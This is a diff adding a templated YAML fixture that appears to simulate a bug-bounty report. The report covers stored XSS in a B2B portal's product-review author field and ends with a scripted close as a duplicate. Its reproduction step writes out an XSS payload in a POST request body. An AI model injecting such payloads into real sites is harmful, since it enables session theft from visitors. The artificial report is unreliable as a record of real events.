@@ -1,0 +1,32 @@
+id: BRM-263
+title: "Stored XSS via product review author field (B2B portal)"
+vulnerability_information: |
+  ## Summary
+  Stored XSS via product review author field (B2B portal).
+
+  ## Steps to reproduce
+  ```
+  POST {{base_url}}/api/Products/1/reviews
+  {"message":"ok","author":"<img src=x onerror=alert(document.domain)>"}
+  ```
+
+  ## Observed
+  Script runs for every visitor of product 1.
+
+  ## Impact
+  Session theft from any shopper who opens the product.
+
+  Tested with two accounts I own. Let me know if anything is unclear.
+impact: |
+  Session theft from any shopper who opens the product.
+timeline:
+  - after: 1d
+    by: team
+    do: comment
+    internal: true
+    message: "Same root cause as {{report:BRM-254}}."
+  - after: 15m
+    by: team
+    do: state
+    state: duplicate
+    message: "Thanks — this was already reported in {{report:BRM-254}}, so we're closing it as a duplicate."
